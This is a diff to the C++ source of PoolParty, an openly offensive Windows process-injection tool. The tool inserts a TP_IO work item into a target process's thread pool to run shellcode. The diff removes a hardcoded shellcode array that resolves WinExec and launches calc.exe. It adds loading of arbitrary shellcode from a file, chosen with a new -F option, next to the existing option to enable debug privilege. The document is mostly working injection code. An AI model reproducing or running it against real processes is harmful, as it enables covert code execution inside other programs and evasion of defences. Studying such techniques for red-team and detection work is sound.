@@ -1,40 +1,43 @@
 #include "PoolParty.hpp"
+#include <iostream>
+#include <fstream>
 
-unsigned char g_Shellcode[] = 
-"\xE8\xBA\x00\x00\x00\x48\x8D\xB8\x9E\x00\x00\x00"
-"\x48\x31\xC9\x65\x48\x8B\x41\x60\x48\x8B\x40\x18"
-"\x48\x8B\x70\x20\x48\xAD\x48\x96\x48\xAD\x48\x8B"
-"\x58\x20\x4D\x31\xC0\x44\x8B\x43\x3C\x4C\x89\xC2"
-"\x48\x01\xDA\x44\x8B\x82\x88\x00\x00\x00\x49\x01"
-"\xD8\x48\x31\xF6\x41\x8B\x70\x20\x48\x01\xDE\x48"
-"\x31\xC9\x49\xB9\x47\x65\x74\x50\x72\x6F\x63\x41"
-"\x48\xFF\xC1\x48\x31\xC0\x8B\x04\x8E\x48\x01\xD8"
-"\x4C\x39\x08\x75\xEF\x48\x31\xF6\x41\x8B\x70\x24"
-"\x48\x01\xDE\x66\x8B\x0C\x4E\x48\x31\xF6\x41\x8B"
-"\x70\x1C\x48\x01\xDE\x48\x31\xD2\x8B\x14\x8E\x48"
-"\x01\xDA\x49\x89\xD4\x48\xB9\x57\x69\x6E\x45\x78"
-"\x65\x63\x00\x51\x48\x89\xE2\x48\x89\xD9\x48\x83"
-"\xEC\x30\x41\xFF\xD4\x48\x83\xC4\x30\x48\x83\xC4"
-"\x10\x48\x89\xC6\x48\x89\xF9\x48\x31\xD2\x48\xFF"
-"\xC2\x48\x83\xEC\x20\xFF\xD6\xEB\xFE\x48\x8B\x04"
-"\x24\xC3\C:\\Windows\\System32\\calc.exe\x00";
 
-auto g_szShellcodeSize = sizeof(g_Shellcode);
+bool ReadShellcodeFromFile(const std::string& path, std::unique_ptr<unsigned char[]>& buffer, size_t& size)
+{
+	std::ifstream file(path, std::ios::binary | std::ios::ate);
+	if (!file) {
+		std::cerr << "[!] Failed to open shellcode file: " << path << std::endl;
+		return false;
+	}
+
+	size = static_cast<size_t>(file.tellg());
+	buffer = std::make_unique<unsigned char[]>(size);
+
+	file.seekg(0, std::ios::beg);
+	if (!file.read(reinterpret_cast<char*>(buffer.get()), size)) {
+		std::cerr << "[!] Failed to read shellcode file: " << path << std::endl;
+		return false;
+	}
+
+	BOOST_LOG_TRIVIAL(info) << "Loaded shellcode (" << size << " bytes) from: " << path;
+	return true;
+}
 
 void PrintUsage()
 {
-	std::cout << "usage: PoolParty.exe -P <TARGET PID> [-D]" << std::endl << std::endl <<
+	std::cout << "usage: PoolParty.exe -P <TARGET PID> -F <SHELLCODE FILE>" << std::endl << std::endl <<
 		"VARIANT:" << std::endl <<
 		"------" << std::endl << std::endl <<
 		"(RemoteTpIoInsertion) " << std::endl << "\t+ Insert TP_IO work item to the target process's thread pool" << std::endl << std::endl <<
 		"EXAMPLES:" << std::endl <<
 		"------" << std::endl << std::endl <<
-		"RemoteTpIoInsertion against pid 1234 " << std::endl << "\t>>PoolParty.exe -P 1234" << std::endl << std::endl <<
-		"RemoteTpIoInsertion against pid 1234 with debug privileges" << std::endl << "\t>>PoolParty.exe -P 1234 -D" << std::endl << std::endl;
+		"RemoteTpIoInsertion against pid 1234 " << std::endl << "\t>>PoolParty.exe -P 1234 -F test.bin" << std::endl << std::endl <<
+		"RemoteTpIoInsertion against pid 1234 with debug privileges" << std::endl << "\t>>PoolParty.exe -P 1234 -D -F test.bin" << std::endl << std::endl;
 }
 
 POOL_PARTY_CMD_ARGS ParseArgs(int argc, char** argv) {
-	if (argc < 3) {
+	if (argc < 5) {
 		PrintUsage();
 		throw std::runtime_error("Too few arguments supplied ");
 	}
@@ -54,6 +57,10 @@ POOL_PARTY_CMD_ARGS ParseArgs(int argc, char** argv) {
 		if (CmdArg == "-D" || CmdArg == "--debug-privilege")
 		{
 			CmdArgs.bDebugPrivilege = TRUE;
+			continue;
+		}
+		if (CmdArg == "-F" || CmdArg == "--shellcode-file") {
+			CmdArgs.ShellcodeFilePath = args.at(++i);
 			continue;
 		}
 		PrintUsage();
@@ -87,13 +94,26 @@ int main(int argc, char** argv)
 	{
 		const auto CmdArgs = ParseArgs(argc, argv);
 
+		std::unique_ptr<unsigned char[]> shellcode;
+		size_t shellcodeSize = 0;
+
+		if (!CmdArgs.ShellcodeFilePath.empty()) {
+			if (!ReadShellcodeFromFile(CmdArgs.ShellcodeFilePath, shellcode, shellcodeSize)) {
+				throw std::runtime_error("[-] Could not load shellcode from file.");
+			}
+		}
+		else {
+			throw std::runtime_error("[-] Shellcode file path must be provided with -F option.");
+		}
+
+
 		if (CmdArgs.bDebugPrivilege)
 		{
 			w_RtlAdjustPrivilege(SeDebugPrivilege, TRUE, FALSE);
 			BOOST_LOG_TRIVIAL(info) << "Retrieved SeDebugPrivilege successfully";
 		}
 
-		const auto Injector = std::make_unique<RemoteTpIoInsertion>(CmdArgs.TargetPid, g_Shellcode, g_szShellcodeSize);
+		const auto Injector = std::make_unique<RemoteTpIoInsertion>(CmdArgs.TargetPid, shellcode.get(), shellcodeSize);
 		Injector->Inject();
 	}
 	catch (const std::exception& ex) 
